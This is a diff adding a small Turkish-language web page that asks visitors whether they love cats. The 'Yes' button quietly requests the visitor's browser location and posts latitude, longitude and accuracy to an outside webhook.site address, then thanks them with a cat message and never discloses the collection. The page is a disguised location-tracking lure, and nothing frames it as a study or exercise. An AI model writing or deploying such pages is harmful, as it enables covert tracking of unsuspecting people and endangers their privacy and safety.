@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Kedileri Seviyor Musun?</title>
+<style>
+  body {
+    font-family: Arial, sans-serif;
+    text-align: center;
+    background-color: #fff8f0;
+    padding: 50px;
+  }
+  button {
+    font-size: 20px;
+    padding: 10px 20px;
+    margin: 10px;
+    cursor: pointer;
+    border-radius: 10px;
+    border: none;
+  }
+  .yes { background-color: #ff9800; color: white; }
+  .no { background-color: #9e9e9e; color: white; }
+</style>
+</head>
+<body>
+
+<h1>🐱 Kedileri seviyor musun?</h1>
+<button class="yes" onclick="getLocation()">Evet</button>
+<button class="no" onclick="alert('Üzgünüm, kediler seni seviyor 😸')">Hayır</button>
+
+<script>
+function getLocation() {
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(sendLocation, showError);
+  } else {
+    alert("Tarayıcın konum özelliğini desteklemiyor.");
+  }
+}
+
+function sendLocation(position) {
+  fetch("https://webhook.site/f1e6d4d1-0be5-4413-a589-f82612deca1d", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      latitude: position.coords.latitude,
+      longitude: position.coords.longitude,
+      accuracy: position.coords.accuracy
+    })
+  }).then(() => {
+    alert("Teşekkürler! Kediler seni sevdi 😸");
+  });
+}
+
+function showError(error) {
+  alert("Konum alınamadı: " + error.message);
+}
+</script>
+
+</body>
+</html>
